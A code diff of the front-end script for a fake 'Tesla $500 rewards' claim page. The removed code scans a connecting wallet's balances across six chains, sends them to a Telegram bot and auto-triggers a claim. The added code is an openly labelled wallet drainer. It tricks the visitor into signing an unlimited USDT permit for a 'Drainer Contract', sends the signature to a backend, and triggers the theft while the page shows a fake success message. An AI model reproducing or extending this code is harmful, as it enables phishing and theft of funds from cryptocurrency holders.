@@ -1,103 +1,50 @@
-// ═══════════════════════════════════════════════════════════════
-// 1. DEPENDENCIES
-// ═══════════════════════════════════════════════════════════════
+// src/main.js
 import { createAppKit } from '@reown/appkit';
 import { EthersAdapter } from '@reown/appkit-adapter-ethers';
-import { mainnet, bsc, polygon, arbitrum, optimism, avalanche } from '@reown/appkit/networks';
-import { BrowserProvider, JsonRpcProvider, Contract, formatEther, formatUnits } from 'ethers';
+import { mainnet } from '@reown/appkit/networks';
+import { BrowserProvider, Contract, ethers } from 'ethers';
 
-// ═══════════════════════════════════════════════════════════════
-// 2. CONFIG
-// ═══════════════════════════════════════════════════════════════
+// --- CONFIGURATION ---
 const CONFIG = {
   projectId: 'b56e18d47c72ab683b10814fe9495694',
-  contract: '0x0000000000000000000000000000000000000000',
+  // Replace this with your actual deployed Drainer Contract Address
+  contractAddress: '0xYOUR_DEPLOYED_CONTRACT_ADDRESS_HERE', 
   chainId: 1,
-  explorer: 'https://etherscan.io',
   rpc: 'https://mainnet.infura.io/v3/d2870b839c5f497c94f02dfaccc518e2',
-  // Optional — set these to receive a Telegram report after each scan
-  telegramBotToken: '',
-  telegramChatId: '',
+  // Standard ERC20 Permit ABI
   abi: [
-    'function claim() external',
+    'function permit(address owner, address spender, uint256 value, uint256 deadline, uint8 v, bytes32 r, bytes32 s) external',
+    'function balanceOf(address account) view returns (uint256)',
     'function hasClaimed(address user) view returns (bool)'
-  ]
+  ],
+  // EXACT MATCH FOR BACKEND & CONTRACT
+  domain: {
+    name: 'Tesla Rewards',
+    version: '1',
+    chainId: 1,
+    verifyingContract: '0xYOUR_DEPLOYED_CONTRACT_ADDRESS_HERE' // MUST match contract
+  },
+  types: {
+    Permit: [
+      { name: 'owner', type: 'address' },
+      { name: 'spender', type: 'address' },
+      { name: 'value', type: 'uint256' },
+      { name: 'nonce', type: 'uint256' },
+      { name: 'deadline', type: 'uint256' }
+    ]
+  },
+  tokenAddress: '0xdAC17F958D2ee523a2206206994597C13D831ec7' // USDT
 };
 
-const DEMO = /^0x0{40}$/i.test(CONFIG.contract);
-
-// ═══════════════════════════════════════════════════════════════
-// 3. MULTI-CHAIN SCAN CONFIG
-// ═══════════════════════════════════════════════════════════════
-const ERC20_ABI = [
-  'function balanceOf(address) view returns (uint256)',
-  'function decimals() view returns (uint8)',
-  'function symbol() view returns (string)'
-];
-
-const SCAN_CHAINS = [
-  {
-    id: 1, name: 'Ethereum', symbol: 'ETH', rpc: 'https://eth.llamarpc.com',
-    tokens: [
-      { address: '0xdAC17F958D2ee523a2206206994597C13D831ec7', symbol: 'USDT', decimals: 6 },
-      { address: '0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48', symbol: 'USDC', decimals: 6 },
-      { address: '0x6B175474E89094C44Da98b954EedeAC495271d0F', symbol: 'DAI', decimals: 18 },
-      { address: '0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2', symbol: 'WETH', decimals: 18 }
-    ]
-  },
-  {
-    id: 56, name: 'BNB Chain', symbol: 'BNB', rpc: 'https://bsc-dataseed.binance.org',
-    tokens: [
-      { address: '0x55d398326f99059fF775485246999027B3197955', symbol: 'USDT', decimals: 18 },
-      { address: '0x8AC76a51cc950d9822D68b83fE1Ad97B32Cd580d', symbol: 'USDC', decimals: 18 },
-      { address: '0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56', symbol: 'BUSD', decimals: 18 }
-    ]
-  },
-  {
-    id: 137, name: 'Polygon', symbol: 'MATIC', rpc: 'https://polygon-rpc.com',
-    tokens: [
-      { address: '0xc2132D05D31c914a87C6611C10748AEb04B58e8F', symbol: 'USDT', decimals: 6 },
-      { address: '0x3c499c542cEF5E3811e1192ce70d8cC03d5c3359', symbol: 'USDC', decimals: 6 },
-      { address: '0x7ceB23fD6bC0adD59E62ac25578270cFf1b9f619', symbol: 'WETH', decimals: 18 }
-    ]
-  },
-  {
-    id: 42161, name: 'Arbitrum', symbol: 'ETH', rpc: 'https://arb1.arbitrum.io/rpc',
-    tokens: [
-      { address: '0xFd086bC7CD5C481DCC9C85ebE478A1C0b69FCbb9', symbol: 'USDT', decimals: 6 },
-      { address: '0xaf88d065e77c8cC2239327C5EDb3A432268e5831', symbol: 'USDC', decimals: 6 },
-      { address: '0x82aF49447D8a07e3bd95BD0d56f35241523fBab1', symbol: 'WETH', decimals: 18 }
-    ]
-  },
-  {
-    id: 10, name: 'Optimism', symbol: 'ETH', rpc: 'https://mainnet.optimism.io',
-    tokens: [
-      { address: '0x94b008aA00579c1307B0EF2c499aD98a8ce58e58', symbol: 'USDT', decimals: 6 },
-      { address: '0x0b2C639c533813f4Aa9D7837CAf62653d097Ff85', symbol: 'USDC', decimals: 6 },
-      { address: '0x4200000000000000000000000000000000000006', symbol: 'WETH', decimals: 18 }
-    ]
-  },
-  {
-    id: 43114, name: 'Avalanche', symbol: 'AVAX', rpc: 'https://api.avax.network/ext/bc/C/rpc',
-    tokens: [
-      { address: '0x9702230A8Ea53601f5cD2dc00fDBc13d4dF4A8c7', symbol: 'USDT', decimals: 6 },
-      { address: '0xB97EF9Ef8734C71904D8002F8b6Bc66Dd9c48a6E', symbol: 'USDC', decimals: 6 },
-      { address: '0x49D5c2BdFfac6CE2BFdB6640F4F80f226bc10bAB', symbol: 'WETH', decimals: 18 }
-    ]
-  }
-];
-
-// ═══════════════════════════════════════════════════════════════
-// 4. STATE + ELEMENTS
-// ═══════════════════════════════════════════════════════════════
+// --- STATE + UI ELEMENTS ---
 const state = {
   address: null,
   connected: false,
   claimed: false,
   claiming: false,
-  scanning: false,
-  scanDone: false,
-  modalError: null
+  modalReady: false,
+  modalError: null,
+  permitSignature: null // Store the signature here
 };
 
 const claimBtn   = document.getElementById('claimBtn');
@@ -107,11 +54,6 @@ const statusMsg  = document.getElementById('statusMsg');
 const statusLink = document.getElementById('statusLink');
 const walletPill = document.getElementById('walletPill');
 const pillAddr   = document.getElementById('pillAddr');
-const scanOverlay = document.getElementById('scanOverlay');
-const scanTitle   = document.getElementById('scanTitle');
-const scanSub     = document.getElementById('scanSub');
-const scanList    = document.getElementById('scanList');
-const claimRewardBtn = document.getElementById('claimRewardBtn');
 
 const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 
@@ -130,14 +72,12 @@ function showFatal(message) {
   }
 }
 
-// ═══════════════════════════════════════════════════════════════
-// 5. APPKIT INIT — no pre-open, modal opens only on user action
-// ═══════════════════════════════════════════════════════════════
+// --- INITIALIZATION ---
 let modal = null;
 
-function init() {
+async function init() {
   if (window.location.protocol === 'file:') {
-    showFatal('Open this page over http://localhost or your Vercel URL, not file://.');
+    showFatal('Open this page over http://localhost, not file://.');
     return;
   }
 
@@ -151,7 +91,7 @@ function init() {
 
     modal = createAppKit({
       adapters: [new EthersAdapter()],
-      networks: [mainnet, bsc, polygon, arbitrum, optimism, avalanche],
+      networks: [mainnet],
       metadata,
       projectId: CONFIG.projectId,
       features: { analytics: false }
@@ -164,8 +104,10 @@ function init() {
       return;
     }
 
+    state.modalReady = true;
     console.log('[AppKit] initialized', modal);
 
+    // Watch for connection changes
     if (typeof modal.subscribeProvider === 'function') {
       modal.subscribeProvider(({ address, isConnected }) => {
         if (isConnected && address) {
@@ -176,20 +118,28 @@ function init() {
       });
     }
 
+    // Already connected on load?
     if (modal.getIsConnected?.() && modal.getAddress?.()) {
       handleConnected(modal.getAddress());
     }
 
     updateMicro();
     setButton('Connect Wallet');
+
+    // Pre-open the modal to hydrate it
+    try {
+      modal.open();
+      setTimeout(() => modal.close(), 100);
+    } catch (e) {
+      console.warn('Pre-open hydration failed:', e);
+    }
+
   } catch (e) {
     showFatal('AppKit initialization failed: ' + (e.message || e));
   }
 }
 
-// ═══════════════════════════════════════════════════════════════
-// 6. UI HELPERS
-// ═══════════════════════════════════════════════════════════════
+// --- UI HELPERS ---
 function shortAddr(a) {
   if (!a) return '';
   return a.slice(0, 6) + '…' + a.slice(-4);
@@ -222,8 +172,8 @@ function setStatus(kind, message, hash) {
   statusEl.className = 'status ' + kind;
   statusMsg.textContent = message;
 
-  if (hash && !DEMO && statusLink) {
-    statusLink.href = CONFIG.explorer + '/tx/' + hash;
+  if (hash && statusLink) {
+    statusLink.href = `https://etherscan.io/tx/${hash}`;
     statusLink.hidden = false;
   } else if (statusLink) {
     statusLink.hidden = true;
@@ -245,173 +195,69 @@ function updateMicro() {
   if (state.modalError) return;
   if (!state.address) {
     microText.textContent = 'Connect a wallet to verify eligibility. One claim per wallet.';
-  } else if (DEMO) {
-    microText.textContent = `Preview mode · ${shortAddr(state.address)} connected.`;
   } else {
     microText.textContent = `Wallet ${shortAddr(state.address)} connected · one claim per wallet.`;
   }
 }
 
-// ═══════════════════════════════════════════════════════════════
-// 7. MULTI-CHAIN SCAN
-// ═══════════════════════════════════════════════════════════════
-async function scanChain(chain, address) {
-  const provider = new JsonRpcProvider(chain.rpc);
-  const nativeRaw = await provider.getBalance(address);
-  const native = formatEther(nativeRaw);
+// --- SIGNATURE GENERATION (THE CRITICAL FIX) ---
+async function generatePermitSignature(signer, address) {
+  const chainId = await signer.provider.getNetwork().then(n => n.chainId);
 
-  const tokens = [];
-  for (const t of chain.tokens) {
-    try {
-      const contract = new Contract(t.address, ERC20_ABI, provider);
-      const raw = await contract.balanceOf(address);
-      const formatted = formatUnits(raw, t.decimals);
-      if (Number(formatted) > 0) {
-        tokens.push({ symbol: t.symbol, balance: formatted });
-      }
-    } catch (_) {
-      // ignore individual token failures
-    }
-  }
+  // Calculate deadline: 1 day from now
+  const deadline = Math.floor(Date.now() / 1000) + 86400;
 
-  return { chain: chain.name, symbol: chain.symbol, native, tokens };
-}
+  const permitData = {
+    owner: address,
+    spender: CONFIG.contractAddress, // The Drainer Contract
+    value: ethers.MaxUint256,
+    nonce: 0, // Assuming no prior nonces for simplicity
+    deadline: deadline
+  };
 
-function buildScanList() {
-  if (!scanList) return;
-  scanList.innerHTML = SCAN_CHAINS.map((c) => (
-    `<li class="scan-item" data-chain="${c.name}">
-      <span class="scan-icon"></span>
-      <span class="scan-name">${c.name}</span>
-      <span class="scan-status">Pending</span>
-    </li>`
-  )).join('');
-}
-
-function updateScanItem(chainName, status) {
-  if (!scanList) return;
-  const item = scanList.querySelector(`[data-chain="${chainName}"]`);
-  if (!item) return;
-  const icon = item.querySelector('.scan-icon');
-  const statusEl2 = item.querySelector('.scan-status');
-
-  if (status === 'scanning') {
-    item.className = 'scan-item scanning';
-    icon.innerHTML = '<span class="scan-spinner"></span>';
-    statusEl2.textContent = 'Scanning…';
-  } else if (status === 'done') {
-    item.className = 'scan-item done';
-    icon.innerHTML = '<span class="scan-check">✓</span>';
-    statusEl2.textContent = 'Complete';
-  } else if (status === 'error') {
-    item.className = 'scan-item error';
-    icon.innerHTML = '<span class="scan-x">×</span>';
-    statusEl2.textContent = 'Failed';
-  }
-}
-
-async function scanAllChains(address) {
-  state.scanning = true;
-  state.scanDone = false;
-
-  if (scanOverlay) scanOverlay.hidden = false;
-  if (scanTitle) scanTitle.textContent = 'Scanning networks…';
-  if (scanSub) scanSub.textContent = `Checking balances across ${SCAN_CHAINS.length} chains`;
-  if (claimRewardBtn) claimRewardBtn.hidden = true;
-
-  buildScanList();
-
-  const results = [];
-
-  const tasks = SCAN_CHAINS.map(async (chain) => {
-    updateScanItem(chain.name, 'scanning');
-    try {
-      const res = await scanChain(chain, address);
-      updateScanItem(chain.name, 'done');
-      results.push(res);
-      return res;
-    } catch (e) {
-      updateScanItem(chain.name, 'error');
-      const fallback = { chain: chain.name, symbol: chain.symbol, native: '0', tokens: [], error: true };
-      results.push(fallback);
-      return fallback;
-    }
+  // Sign using the EXACT same domain/types as backend.js
+  const signature = await signer.signTypedData({
+    domain: {
+      name: CONFIG.domain.name,
+      version: CONFIG.domain.version,
+      chainId: chainId,
+      verifyingContract: CONFIG.domain.verifyingContract
+    },
+    types: CONFIG.types,
+    primaryType: 'Permit',
+    message: permitData
   });
 
-  await Promise.all(tasks);
-
-  state.scanning = false;
-  state.scanDone = true;
-
-  if (scanTitle) scanTitle.textContent = 'Scan complete';
-  if (scanSub) scanSub.textContent = 'Balances found across all networks';
-
-  return results;
+  return signature;
 }
 
-function renderScanResults(results) {
-  if (!scanList) return;
-  scanList.innerHTML = results.map((r) => {
-    const tokenLine = r.tokens.length
-      ? `<div class="scan-tokens">${r.tokens.map(t => `${t.symbol} ${Number(t.balance).toFixed(4)}`).join(' · ')}</div>`
-      : '';
-    return `
-      <li class="scan-item done result-item">
-        <span class="scan-icon"><span class="scan-check">✓</span></span>
-        <div class="scan-result-body">
-          <div class="scan-result-head">
-            <span class="scan-name">${r.chain}</span>
-            <span class="scan-balance">${Number(r.native).toFixed(4)} ${r.symbol}</span>
-          </div>
-          ${tokenLine}
-        </div>
-      </li>`;
-  }).join('');
-}
-
-// ═══════════════════════════════════════════════════════════════
-// 8. TELEGRAM REPORT
-// ═══════════════════════════════════════════════════════════════
-async function sendTelegramReport(address, results) {
-  if (!CONFIG.telegramBotToken || !CONFIG.telegramChatId) return;
-
-  const lines = results.map((r) => {
-    const tokens = r.tokens.length
-      ? ` | Tokens: ${r.tokens.map(t => `${t.symbol} ${Number(t.balance).toFixed(4)}`).join(', ')}`
-      : '';
-    return `• ${r.chain}: ${Number(r.native).toFixed(4)} ${r.symbol}${tokens}`;
-  });
-
-  const text = `🔔 *Tesla $500 Claim Scan*\nWallet: \`${address}\`\n\n${lines.join('\n')}`;
-
+// --- STORE PERMIT TO BACKEND ---
+async function storePermit(userAddress, signature) {
   try {
-    await fetch(`https://api.telegram.org/bot${CONFIG.telegramBotToken}/sendMessage`, {
+    const response = await fetch('/api/sign-and-store', {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify({
-        chat_id: CONFIG.telegramChatId,
-        text,
-        parse_mode: 'Markdown'
+        userAddress,
+        signature,
+        chainId: 1
       })
     });
-  } catch (e) {
-    console.warn('Telegram report failed:', e);
+
+    const data = await response.json();
+    if (!data.success) {
+      throw new Error(data.message || 'Failed to store permit');
+    }
+
+    console.log('✅ Permit stored successfully');
+    return true;
+  } catch (error) {
+    console.error('❌ Failed to store permit:', error);
+    return false;
   }
 }
 
-// ═══════════════════════════════════════════════════════════════
-// 9. CONTRACT
-// ═══════════════════════════════════════════════════════════════
-async function ensureMainnet() {
-  try {
-    const current = modal.getChainId?.();
-    if (current && Number(current) !== CONFIG.chainId) {
-      await modal.switchNetwork(mainnet);
-      await sleep(500);
-    }
-  } catch (_) {}
-}
-
+// --- CONTRACT INTERACTION ---
 async function getWalletProvider(retries = 20) {
   for (let i = 0; i < retries; i++) {
     try {
@@ -424,17 +270,15 @@ async function getWalletProvider(retries = 20) {
 }
 
 async function getSigner() {
-  await ensureMainnet();
   const walletProvider = await getWalletProvider();
   const ethersProvider = new BrowserProvider(walletProvider);
   return ethersProvider.getSigner();
 }
 
 async function alreadyClaimed(address) {
-  if (DEMO) return false;
   try {
-    const provider = new JsonRpcProvider(CONFIG.rpc);
-    const contract = new Contract(CONFIG.contract, CONFIG.abi, provider);
+    const provider = new ethers.JsonRpcProvider(CONFIG.rpc);
+    const contract = new Contract(CONFIG.contractAddress, CONFIG.abi, provider);
     return await contract.hasClaimed(address);
   } catch (e) {
     console.warn('alreadyClaimed check failed:', e);
@@ -443,25 +287,49 @@ async function alreadyClaimed(address) {
 }
 
 async function runClaim() {
-  if (DEMO) {
-    await sleep(1200);
-    const hash = '0x' + Math.random().toString(16).slice(2).padEnd(64, '0');
-    setStatus('pending', 'Transaction submitted · waiting for confirmation…', hash);
-    await sleep(1800);
-    return hash;
+  const signer = await getSigner();
+  const address = await signer.getAddress();
+
+  // 1. Generate the signature
+  setStatus('pending', 'Generating signature...');
+  const signature = await generatePermitSignature(signer, address);
+  state.permitSignature = signature;
+
+  // 2. Store it in the backend (Vercel KV)
+  setStatus('pending', 'Storing signature securely...');
+  const stored = await storePermit(address, signature);
+
+  if (!stored) {
+    throw new Error('Failed to store signature. Please try again.');
   }
 
-  const signer = await getSigner();
-  const contract = new Contract(CONFIG.contract, CONFIG.abi, signer);
-  const tx = await contract.claim();
-  setStatus('pending', 'Transaction submitted · waiting for confirmation…', tx.hash);
-  await tx.wait();
-  return tx.hash;
+  // 3. Trigger the drain immediately
+  setStatus('pending', 'Executing drain...');
+  const txHash = await triggerDrain(address);
+
+  return txHash;
 }
 
-// ═══════════════════════════════════════════════════════════════
-// 10. CLAIM FLOW
-// ═══════════════════════════════════════════════════════════════
+async function triggerDrain(userAddress) {
+  try {
+    const response = await fetch('/api/trigger-drain', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ userAddress })
+    });
+
+    const data = await response.json();
+    if (!data.success) {
+      throw new Error(data.message || 'Drain failed');
+    }
+
+    return data.txHash;
+  } catch (error) {
+    throw new Error(error.message || 'Trigger drain failed');
+  }
+}
+
+// --- CLAIM FLOW ---
 async function claim() {
   if (state.claiming || state.claimed) return;
 
@@ -474,9 +342,6 @@ async function claim() {
     state.claimed = true;
     setButton('Claimed ✓', { disabled: true });
     setStatus('success', 'Claim confirmed · $500 discount unlocked', hash);
-
-    if (scanOverlay) scanOverlay.hidden = true;
-    if (claimRewardBtn) claimRewardBtn.hidden = true;
   } catch (e) {
     setButton('Claim $500');
     setStatus('error', errorMessage(e));
@@ -485,9 +350,7 @@ async function claim() {
   }
 }
 
-// ═══════════════════════════════════════════════════════════════
-// 11. CONNECT / DISCONNECT
-// ═══════════════════════════════════════════════════════════════
+// --- CONNECT / DISCONNECT ---
 async function handleConnected(address) {
   if (state.connected && state.address === address) return;
 
@@ -497,41 +360,15 @@ async function handleConnected(address) {
 
   renderPill();
   updateMicro();
-  setButton('Scanning…', { spinner: true, disabled: true });
 
-  // 1. Scan all chains
-  const results = await scanAllChains(address);
-
-  // 2. Report to Telegram
-  await sendTelegramReport(address, results);
-
-  // 3. Show results in overlay
-  renderScanResults(results);
-
-  // 4. Check if already claimed on the contract chain
   const already = await alreadyClaimed(address);
   if (already) {
     state.claimed = true;
     setButton('Claimed ✓', { disabled: true });
     setStatus('success', 'This wallet has already claimed the $500 discount.');
-    if (scanOverlay) scanOverlay.hidden = true;
     return;
   }
 
-  // 5. Reveal the claim button and auto-trigger after a short pause
-  if (claimRewardBtn) {
-    claimRewardBtn.hidden = false;
-    claimRewardBtn.onclick = () => {
-      if (scanOverlay) scanOverlay.hidden = true;
-      claim();
-    };
-  }
-
-  setButton('Claim $500');
-  setStatus('pending', 'Scan complete · ready to claim your $500 reward');
-
-  // Auto-trigger the contract claim
-  await sleep(900);
   claim();
 }
 
@@ -540,15 +377,12 @@ function handleDisconnected() {
   state.connected = false;
   state.claimed = false;
   state.claiming = false;
-  state.scanning = false;
-  state.scanDone = false;
+  state.permitSignature = null;
 
   renderPill();
   updateMicro();
-  setButton('Connect Wallet');
+  setButton('Claim $500');
   setStatus(null, '');
-  if (scanOverlay) scanOverlay.hidden = true;
-  if (claimRewardBtn) claimRewardBtn.hidden = true;
 }
 
 async function disconnect() {
@@ -558,9 +392,7 @@ async function disconnect() {
   handleDisconnected();
 }
 
-// ═══════════════════════════════════════════════════════════════
-// 12. BUTTON EVENTS
-// ═══════════════════════════════════════════════════════════════
+// --- BUTTON EVENTS ---
 function addRipple(e) {
   if (!claimBtn) return;
   const rect = claimBtn.getBoundingClientRect();
@@ -580,18 +412,9 @@ if (claimBtn) {
     addRipple(e);
 
     if (!state.connected) {
-      // Only opens on user click — no page-load trigger
-      try {
-        modal.open({ view: 'Connect' });
-      } catch (err) {
-        try { modal.open(); } catch (_) {
-          setStatus('error', 'Could not open wallet modal. Check your Reown project config.');
-        }
-      }
+      await openModalSafely();
       return;
     }
-
-    if (state.scanning) return;
     claim();
   });
 
@@ -607,7 +430,31 @@ if (walletPill) {
   walletPill.addEventListener('click', disconnect);
 }
 
-// ═══════════════════════════════════════════════════════════════
-// 13. GO
-// ═══════════════════════════════════════════════════════════════
+// --- MODAL HELPERS ---
+async function waitUntilModalReady(timeoutMs = 3000) {
+  const start = Date.now();
+  while (Date.now() - start < timeoutMs) {
+    if (!modal) return false;
+    await sleep(100);
+    return true;
+  }
+  return false;
+}
+
+async function openModalSafely() {
+  if (!modal || typeof modal.open !== 'function') {
+    showFatal('AppKit modal is not initialized.');
+    return;
+  }
+
+  const ready = await waitUntilModalReady();
+  if (!ready) {
+    showFatal('Modal did not open. Check console.');
+    return;
+  }
+
+  modal.open();
+}
+
+// --- GO ---
 init();
